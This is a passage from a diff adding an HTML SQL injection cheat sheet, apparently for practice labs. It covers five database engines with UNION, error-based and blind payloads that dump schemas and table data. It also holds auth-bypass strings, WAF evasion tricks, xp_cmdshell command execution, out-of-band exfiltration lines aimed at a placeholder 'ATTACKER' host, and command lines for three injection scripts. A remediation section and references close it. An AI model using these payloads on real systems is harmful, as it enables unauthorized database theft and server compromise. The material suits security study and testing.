WITHIN GROUP (ORDER BY &lt;col1&gt;),NULL FROM &lt;table&gt;-- -</span><span class="ln" data-eng="oracle"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,LISTAGG(&lt;col1&gt;||':'||&lt;col2&gt;||':'||&lt;col3&gt;,',') WITHIN GROUP (ORDER BY &lt;col1&gt;),NULL FROM &lt;table&gt;-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="sqlite"><span class="c-cmt"># SQLite</span></span><span class="ln" data-eng="sqlite"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(&lt;col1&gt;||':'||&lt;col2&gt;||':'||&lt;col3&gt;,char(10)),NULL FROM &lt;table&gt;-- -</span><span class="ln" data-eng="sqlite"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(&lt;col1&gt;||':'||&lt;col2&gt;||':'||&lt;col3&gt;),NULL FROM &lt;table&gt;-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="per-engine-gotchas">Per-engine gotchas</h2>
+<ul>
+<li><strong>Oracle</strong>: every <code>SELECT</code> needs a <code>FROM</code> (<code>FROM dual</code> for constants). <code>LISTAGG</code> truncates at
+  4000 chars (ORA-01489): for large dumps, page by <code>rownum</code>.</li>
+<li><strong>MySQL</strong>: <code>group_concat</code> truncates at 1024 by default (<code>group_concat_max_len</code>). If you can't
+  raise it, page rows with <code>LIMIT n,1</code>.</li>
+<li><strong>MSSQL</strong>: <code>STRING_AGG</code> is 2017+. On older versions use <code>FOR XML</code>:
+  <code>STUFF((SELECT char(10)+name FROM sysobjects WHERE xtype='U' FOR XML PATH('')),1,1,'')</code>.
+  Stacked queries (<code>;</code>) are often allowed.</li>
+<li><strong>PostgreSQL</strong>: <code>||</code> needs text; cast integers with <code>::text</code>.</li>
+<li><strong>UNION types</strong>: Postgres and Oracle are strict. Use <code>NULL</code> in the columns you don't use.</li>
+</ul>
+<h1 id="error-based">Error-based</h1>
+<p>The data travels <strong>inside the error message</strong>. Each engine has a function that reflects text: you
+wrap a scalar subquery in something the engine can't convert, and the value ends up printed in the
+error.</p>
+<h2 id="mysql-mariadb">MySQL / MariaDB</h2>
+<p><code>extractvalue</code> and <code>updatexml</code> throw an XPath error that includes whatever you pass after a <code>~</code>.
+<strong>~32-char limit</strong> per error → page with <code>substr</code>/<code>mid</code>.</p>
+<pre><code><span class="ln">Version:          ' AND extractvalue(1,concat(0x7e,version()))-- -</span><span class="ln">Current database: ' AND extractvalue(1,concat(0x7e,database()))-- -</span><span class="ln">Databases/schemas:' AND extractvalue(1,concat(0x7e,(SELECT group_concat(schema_name) FROM information_schema.schemata)))-- -</span><span class="ln">Tables:           ' AND extractvalue(1,concat(0x7e,(SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database())))-- -</span><span class="ln">Columns:          ' AND extractvalue(1,concat(0x7e,(SELECT group_concat(column_name) FROM information_schema.columns WHERE table_name='&lt;table&gt;')))-- -</span><span class="ln">Dump (paging around the 32-char limit):</span><span class="ln">  ' AND extractvalue(1,concat(0x7e,(SELECT substr(group_concat(&lt;col1&gt;,0x3a,&lt;col2&gt;),1,31) FROM &lt;table&gt;)))-- -</span><span class="ln">  ' AND extractvalue(1,concat(0x7e,(SELECT substr(group_concat(&lt;col1&gt;,0x3a,&lt;col2&gt;),32,31) FROM &lt;table&gt;)))-- -</span><span class="ln">updatexml (equivalent):</span><span class="ln">  ' AND updatexml(1,concat(0x7e,(SELECT database())),1)-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Alternative (double-query / <code>floor(rand)</code>), if <code>extractvalue</code> isn't available:</p>
+<pre><code><span class="ln">' AND (SELECT 1 FROM (SELECT count(*),concat((SELECT database()),0x3a,floor(rand(0)*2)) x FROM information_schema.tables GROUP BY x) y)-- -</span><span class="ln">-&gt; error: Duplicate entry 'dbname:1' for key ...</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="postgresql">PostgreSQL</h2>
+<p>No <code>extractvalue</code>. Force a <strong>cast to integer</strong> of a text; the error reflects the value.</p>
+<pre><code><span class="ln">Version:          ' AND 1=CAST(version() AS int)-- -</span><span class="ln">DB/user:          ' AND 1=CAST(current_database() AS int)-- -   |   ' AND 1=CAST(current_user AS int)-- -</span><span class="ln">Databases/schemas:' AND 1=CAST((SELECT string_agg(schema_name,',') FROM information_schema.schemata) AS int)-- -</span><span class="ln">Tables:           ' AND 1=CAST((SELECT string_agg(table_name,',') FROM information_schema.tables WHERE table_schema='public') AS int)-- -</span><span class="ln">Columns:          ' AND 1=CAST((SELECT string_agg(column_name,',') FROM information_schema.columns WHERE table_name='&lt;table&gt;') AS int)-- -</span><span class="ln">Dump:             ' AND 1=CAST((SELECT string_agg(&lt;col1&gt;||':'||&lt;col2&gt;,',') FROM &lt;table&gt;) AS int)-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p>If the chunk is all digits, the cast won't fail. Prepend a non-numeric marker:
+<code>CAST(('~'||(subquery)) AS int)</code>.</p>
+</blockquote>
+<h2 id="mssql">MSSQL</h2>
+<p>Convert text to <code>int</code> and read the value from "Conversion failed".</p>
+<pre><code><span class="ln">Version:          ' AND 1=CONVERT(int,@@version)-- -</span><span class="ln">DB/user:          ' AND 1=CONVERT(int,DB_NAME())-- -   |   ' AND 1=CONVERT(int,SYSTEM_USER)-- -</span><span class="ln">Databases:        ' AND 1=CONVERT(int,(SELECT STRING_AGG(name,',') FROM sys.databases))-- -</span><span class="ln">Tables:           ' AND 1=CONVERT(int,(SELECT STRING_AGG(table_name,',') FROM information_schema.tables))-- -</span><span class="ln">Columns:          ' AND 1=CONVERT(int,(SELECT STRING_AGG(column_name,',') FROM information_schema.columns WHERE table_name='&lt;table&gt;'))-- -</span><span class="ln">Dump:             ' AND 1=CONVERT(int,(SELECT STRING_AGG(CONCAT(&lt;col1&gt;,':',&lt;col2&gt;),char(10)) FROM &lt;table&gt;))-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p>Without STRING_AGG, iterate: <code>(SELECT TOP 1 table_name FROM information_schema.tables WHERE table_name NOT IN ('seen','already'))</code>.
+MSSQL often allows <strong>stacked queries</strong> (<code>;</code>) → <code>xp_cmdshell</code>, etc.</p>
+</blockquote>
+<h2 id="oracle">Oracle</h2>
+<p>XML parse error with <code>XMLType</code>, which reflects the text. <strong>Returns UPPERCASE</strong> (because of
+<code>UPPER</code>); for case-sensitive data use <code>CTXSYS.DRITHSX.SN</code>.</p>
+<pre><code><span class="ln">Version:</span><span class="ln">' AND 1=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||(SELECT banner FROM v$version WHERE rownum=1)||CHR(62))) FROM dual)-- -</span><span class="ln">Schemas (users):</span><span class="ln">' AND 1=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||(SELECT LISTAGG(username,',') WITHIN GROUP (ORDER BY username) FROM all_users)||CHR(62))) FROM dual)-- -</span><span class="ln">Tables:</span><span class="ln">' AND 1=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||(SELECT LISTAGG(table_name,',') WITHIN GROUP (ORDER BY table_name) FROM user_tables)||CHR(62))) FROM dual)-- -</span><span class="ln">Columns:</span><span class="ln">' AND 1=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||(SELECT LISTAGG(column_name,',') WITHIN GROUP (ORDER BY column_name) FROM all_tab_columns WHERE table_name='&lt;TABLE&gt;')||CHR(62))) FROM dual)-- -</span><span class="ln">Alternative that keeps case (if CTXSYS is available):</span><span class="ln">' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT user FROM dual))-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="sqlite">SQLite</h2>
+<p>The function that reflects text is <code>json_extract</code>: an <strong>invalid path</strong> produces
+<code>JSON path error near '&lt;text&gt;'</code>. We put the data as the path. Goes with <strong><code>OR</code></strong> (short-circuit),
+a valid JSON 1st arg and an invalid path.</p>
+<pre><code><span class="ln">Version:   ' OR json_extract('{}','CTF~'||(SELECT sqlite_version()))-- -</span><span class="ln">Tables:    ' OR json_extract('{}','CTF~'||(SELECT group_concat(name,'|') FROM sqlite_master WHERE type='table'))-- -</span><span class="ln">Columns:   ' OR json_extract('{}','CTF~'||(SELECT group_concat(name,',') FROM pragma_table_info('&lt;table&gt;')))-- -</span><span class="ln">           ' OR json_extract('{}','CTF~'||(SELECT sql FROM sqlite_master WHERE name='&lt;table&gt;'))-- -</span><span class="ln">Dump:      ' OR json_extract('{}','CTF~'||(SELECT group_concat(&lt;col1&gt;||':'||&lt;col2&gt;,'|') FROM &lt;table&gt;))-- -</span><span class="ln">If truncated: ' OR json_extract('{}','CTF~'||(SELECT substr(group_concat(&lt;col1&gt;||':'||&lt;col2&gt;,'|'),1,80) FROM &lt;table&gt;))-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Plan B (usually disabled): <code>load_extension</code> reflects the path →
+<code>' OR load_extension((SELECT sqlite_version()))-- -</code>.</p>
+<h1 id="blind-boolean-and-time">Blind (boolean and time)</h1>
+<p>When there's neither UNION nor a reflected error, only an observable behavior.</p>
+<h2 id="boolean">Boolean</h2>
+<p>The response changes with true/false. You extract char by char with <code>substr</code> + comparison:</p>
+<pre><code><span class="ln" data-eng="mysql">MySQL/Postgres/SQLite:  ' OR (substr((SELECT ...),1,1)='a')-- -</span><span class="ln" data-eng="mysql">                        ' OR (ascii(substr((SELECT ...),1,1))&gt;100)-- -    (unicode() on SQLite)</span><span class="ln" data-eng="oracle">Oracle:                 ' OR (substr((SELECT user FROM dual),1,1)='S')-- -</span><span class="ln" data-eng="mssql">MSSQL:                  ' OR (substring((SELECT TOP 1 name FROM sysobjects),1,1)='a')-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="time-based">Time-based</h2>
+<pre><code><span class="ln" data-eng="mysql">MySQL:     ' OR IF((&lt;cond&gt;),SLEEP(5),0)-- -</span><span class="ln" data-eng="postgres">Postgres:  ' OR (CASE WHEN (&lt;cond&gt;) THEN pg_sleep(5) ELSE pg_sleep(0) END) IS NOT NULL-- -</span><span class="ln" data-eng="mssql">MSSQL:     '; IF (&lt;cond&gt;) WAITFOR DELAY '0:0:5'-- -</span><span class="ln" data-eng="oracle">Oracle:    ' OR (SELECT CASE WHEN (&lt;cond&gt;) THEN DBMS_PIPE.RECEIVE_MESSAGE('a',5) ELSE 1 END FROM dual)=1-- -</span><span class="ln" data-eng="sqlite">SQLite:    ' OR (&lt;cond&gt;) AND 1=like('x',randomblob(100000000))-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p>SQLite has no <code>sleep()</code>; the delay is faked with heavy work (large <code>randomblob</code> or a recursive
+CTE). It's approximate.</p>
+</blockquote>
+<h1 id="bypass-and-evasion">Bypass and evasion</h1>
+<p>Payloads adapted from PayloadsAllTheThings (SQL Injection).</p>
+<h2 id="auth-bypass">Auth bypass</h2>
+<pre><code><span class="ln">' OR '1'='1'-- -</span><span class="ln">' or 1=1 limit 1-- -</span><span class="ln"><span class="c-cmt"># Password via UNION (if the app compares an unsalted MD5): the hash is MD5('P@ssw0rd')</span></span><span class="ln">admin' AND 1=0 UNION ALL SELECT 'admin','161ebd7d45089b3446ee4e0d86dbcf92'-- -</span><span class="ln"><span class="c-cmt"># Raw-MD5 trick in PHP md5($pass,true): use as input  ffifdyop</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p><code>OR 1=1</code> affects <strong>every</strong> row; in an <code>UPDATE</code>/<code>DELETE</code> it can be destructive. Be careful.</p>
+</blockquote>
+<h2 id="waf-filter-evasion">WAF / filter evasion</h2>
+<pre><code><span class="ln"><span class="c-cmt"># No spaces (alternate whitespace, URL-encoded)</span></span><span class="ln">?id=1%09and%091=1%09--      (tab)  ·  %0a LF  ·  %0b VT  ·  %0c FF  ·  %0d CR  ·  %a0 NBSP</span><span class="ln">?id=1/**/and/**/1=1--                (comment as separator)</span><span class="ln">?id=(1)and(1)=(1)--                  (parentheses instead of spaces)</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># No commas</span></span><span class="ln">LIMIT 1 OFFSET 0                     (instead of LIMIT 0,1)</span><span class="ln">SUBSTR('SQL' FROM 1 FOR 1)           (instead of SUBSTR('SQL',1,1))</span><span class="ln">UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT 3)c</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># No '='</span></span><span class="ln">SUBSTRING(VERSION(),1,1) LIKE 5</span><span class="ln">SUBSTRING(VERSION(),1,1) IN (4,3)</span><span class="ln">SUBSTRING(VERSION(),1,1) BETWEEN 3 AND 4</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Operator / case substitution</span></span><span class="ln">aNd / AnD      &amp;&amp;=AND      ||=OR      LIKE/REGEXP = '='      HAVING = WHERE      NOT BETWEEN 0 AND X = '&gt;'</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Comments</span></span><span class="ln">--   #   /* */   /*!12345UNION*/   (MySQL conditional comment)</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="stacked-queries-and-oob-out-of-band">Stacked queries and OOB (out-of-band)</h2>
+<pre><code><span class="ln" data-eng="mssql">MSSQL:  1; EXEC xp_cmdshell('whoami')-- -</span><span class="ln" data-eng="mssql">MSSQL:  exec master..xp_dirtree '//ATTACKER/a'     (forces outbound SMB/DNS)</span><span class="ln" data-eng="mysql">MySQL:  ' UNION SELECT LOAD_FILE('\\\\ATTACKER\\a')-- -   (exfiltration via UNC)</span><span class="ln blank">&nbsp;</span></code></pre>
+<h1 id="using-the-scripts">Using the scripts</h1>
+<p><strong>Three separate scripts, one per technique.</strong> Pick by what the app returns:</p>
+<table>
+<thead>
+<tr>
+<th>The app returns...</th>
+<th>Technique</th>
+<th>Script</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Reflected rows / data</td>
+<td>UNION-based</td>
+<td><code>sqli_union_multi.py</code></td>
+</tr>
+<tr>
+<td>The SQL error text</td>
+<td>error-based</td>
+<td><code>sqli_error_multi.py</code></td>
+</tr>
+<tr>
+<td>Only true/false (or timing)</td>
+<td>blind</td>
+<td><code>sqli_boolean.py</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><strong>Run the attached <code>.py</code> files, don't copy the code from the PDF/web.</strong> Copying from a PDF
+breaks long lines and glues them together (that's what causes a <code>SyntaxError</code>). Download the
+file and run it with <code>python3 name.py ...</code>. Each one has <code>-h</code> with everything.</p>
+</blockquote>
+<p>They're meant for <strong>several labs</strong>, not one: you point at where the injection is and the engine,
+and the rest is parameterized.</p>
+<p>Options common to all three:</p>
+<pre><code><span class="ln">--engine    mysql | postgres | mssql | oracle | sqlite</span><span class="ln">--url       target URL; put * at the injection point (recommended), e.g. '.../search?sku=*'</span><span class="ln">--param     if you don't use *, inject in this parameter (default: sku)</span><span class="ln">--method    GET | POST            --data    POST body (accepts *)</span><span class="ln">--header    'K: V' (repeatable)   --cookie  'name=val; ...'</span><span class="ln">--proxy     http://127.0.0.1:8080 (Burp)     --insecure   (skip TLS verify)</span><span class="ln">--prefix    break-out: '  for string ; ' ' (space) for numeric, base value before the *</span><span class="ln">--op        OR | AND              --suffix  comment: -- -  or  #</span><span class="ln">--db / --table / --dumpcols       another DB / a table's columns / dump</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>The payload is assembled as <code>PREFIX  OP  &lt;technique&gt;  SUFFIX</code>. To avoid depending on each app's
+exact error text, the data travels between markers (<code>SXS…EXE</code> in error-based, <code>ST4RT…3ND3</code> in
+union), and the response HTML is unescaped.</p>
+<h3 id="sqli_union_multipy">sqli_union_multi.py</h3>
+<p>Find <code>--cols</code> first by hand (with <code>ORDER BY</code>) and <code>--vis</code> (with <code>' UNION SELECT 'a','b','c'-- -</code>).</p>
+<pre><code><span class="ln">python3 sqli_union_multi.py --engine mysql --url 'http://host/search?sku=*' --cols 3 --vis 2</span><span class="ln">python3 sqli_union_multi.py --engine mysql --url 'http://host/item?id=1*' --prefix ' ' --cols 3 --vis 2 --table YOUR_TABLE --dumpcols col1,col2,col3</span><span class="ln">python3 sqli_union_multi.py --engine mssql --url 'http://host/x?sku=*' --cols 3 --vis 2 --db corp</span><span class="ln blank">&nbsp;</span></code></pre>
+<h3 id="sqli_error_multipy">sqli_error_multi.py</h3>
+<p>Just the engine. It puts the data between <code>SXS…EXE</code> inside a value the engine can't convert and
+reads it from the error (works even if the app has its own error page).</p>
+<pre><code><span class="ln">python3 sqli_error_multi.py --engine sqlite --url 'http://127.0.0.1:8080/search?sku=*'</span><span class="ln">python3 sqli_error_multi.py --engine mysql  --url 'http://host/item?id=1*' --prefix ' ' --table YOUR_TABLE --dumpcols col1,col2</span><span class="ln">python3 sqli_error_multi.py --engine mssql  --url http://host/login --method POST --data 'user=*&amp;pass=x'</span><span class="ln blank">&nbsp;</span></code></pre>
+<h3 id="sqli_booleanpy">sqli_boolean.py</h3>
+<p>Define the oracle with <code>--false-mark</code> (text when the condition is FALSE) or <code>--true-mark</code> (text
+when TRUE). <code>--engine</code> picks the functions (<code>unicode/substr</code> on SQLite, <code>ascii/substring/len</code>
+on the rest).</p>
+<pre><code><span class="ln">python3 sqli_boolean.py --engine sqlite --url 'http://127.0.0.1:8080/search?sku=*' --false-mark 'No results'</span><span class="ln">python3 sqli_boolean.py --engine mysql  --url 'http://host/item?id=1*' --prefix ' ' --true-mark 'Welcome' \</span><span class="ln">        --expr &quot;(SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database())&quot;</span><span class="ln blank">&nbsp;</span></code></pre>
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li><strong>Parameterized queries / prepared statements</strong>: bind parameters, never concatenate input. The
+  only real fix; it kills UNION, error and blind at once.</li>
+<li><strong>Don't expose SQL errors</strong> to the client: log internally + generic message. Only removes
+  error-based; if you don't parameterize, the rest remains.</li>
+<li><strong>Least privilege</strong> for the DB account; disable dangerous functions (<code>load_extension</code>,
+  <code>xp_cmdshell</code>, unneeded <code>CTXSYS</code> packages).</li>
+<li><strong>Input validation</strong> with an allowlist when the format is known.</li>
+<li>WAF as a secondary layer, never the primary control.</li>
+</ul>
+<h1 id="cheat-sheet-per-engine">Cheat-sheet per engine</h1>
+<table>
+<thead>
+<tr>
+<th>Task</th>
+<th>MySQL/MariaDB</th>
+<th>PostgreSQL</th>
+<th>MSSQL</th>
+<th>Oracle</th>
+<th>SQLite</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Version</td>
+<td><code>@@version</code></td>
+<td><code>version()</code></td>
+<td><code>@@version</code></td>
+<td><code>v$version</code></td>
+<td><code>sqlite_version()</code></td>
+</tr>
+<tr>
+<td>Current DB</td>
+<td><code>database()</code></td>
+<td><code>current_database()</code></td>
+<td><code>DB_NAME()</code></td>
+<td><code>global_name</code></td>
+<td><code>main</code></td>
+</tr>
+<tr>
+<td>User</td>
+<td><code>current_user()</code></td>
+<td><code>current_user</code></td>
+<td><code>SYSTEM_USER</code></td>
+<td><code>user</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td>DBs/schemas</td>
+<td><code>information_schema.schemata</code></td>
+<td><code>schemata</code> / <code>pg_database</code></td>
+<td><code>sys.databases</code></td>
+<td><code>all_users</code></td>
+<td><code>pragma_database_list</code></td>
+</tr>
+<tr>
+<td>Tables</td>
+<td><code>information_schema.tables</code></td>
+<td><code>information_schema.tables</code></td>
+<td><code>information_schema.tables</code></td>
+<td><code>all_tables</code>/<code>user_tables</code></td>
+<td><code>sqlite_master</code></td>
+</tr>
+<tr>
+<td>Columns</td>
+<td><code>information_schema.columns</code></td>
+<td><code>information_schema.columns</code></td>
+<td><code>information_schema.columns</code></td>
+<td><code>all_tab_columns</code></td>
+<td><code>pragma_table_info()</code></td>
+</tr>
+<tr>
+<td>Row concat</td>
+<td><code>group_concat(...)</code></td>
+<td><code>string_agg(...)</code></td>
+<td><code>STRING_AGG(...)</code></td>
+<td><code>LISTAGG(...)</code></td>
+<td><code>group_concat(...)</code></td>
+</tr>
+<tr>
+<td>Error-based</td>
+<td><code>extractvalue</code>/<code>updatexml</code></td>
+<td><code>CAST(.. AS int)</code></td>
+<td><code>CONVERT(int,..)</code></td>
+<td><code>XMLType</code> / <code>CTXSYS.DRITHSX.SN</code></td>
+<td><code>json_extract</code> invalid path</td>
+</tr>
+<tr>
+<td>Sleep</td>
+<td><code>SLEEP(n)</code></td>
+<td><code>pg_sleep(n)</code></td>
+<td><code>WAITFOR DELAY</code></td>
+<td><code>DBMS_PIPE.RECEIVE_MESSAGE</code></td>
+<td><code>randomblob</code> (approx.)</td>
+</tr>
+</tbody>
+</table>
+<p><strong>UNION common:</strong> <code>' UNION SELECT NULL,&lt;payload&gt;,NULL-- -</code> (Oracle: <code>... FROM dual</code>).
+<strong>Error-based common:</strong> wrap <code>(text subquery)</code> in the engine's reflecting function.</p>
+<h1 id="references">References</h1>
+<ul>
+<li>PayloadsAllTheThings — <em>SQL Injection</em>: <code>github.com/swisskyrepo/PayloadsAllTheThings</code></li>
+<li>PortSwigger Web Security Academy — <em>SQL injection</em> and <em>cheat sheet</em>:
+  <code>portswigger.net/web-security/sql-injection</code></li>
+<li>OWASP — <em>SQL Injection Prevention Cheat Sheet</em>: <code>cheatsheetseries.owasp.org</code></li>
+<li>SQLite — <em>The JSON1 Extension</em>: <code>sqlite.org/json1.html</code></li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+// filtro por motor
+document.querySelectorAll('.chip').forEach(c=>c.onclick=()=>{
+  const e=c.dataset.eng;
+  document.querySelectorAll('.chip').forEach(x=>x.classList.remove('on'));
+  const cls=[...document.body.classList].find(x=>x.startsWith('eng-'));
+  if(cls) document.body.classList.remove(cls);
+  if(e){document.body.classList.add('eng-'+e);c.classList.add('on');}
+  else{document.querySelector('.chip[data-eng=""]').classList.add('on');}
+});
+
+// tema
+const KEY='sqli-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
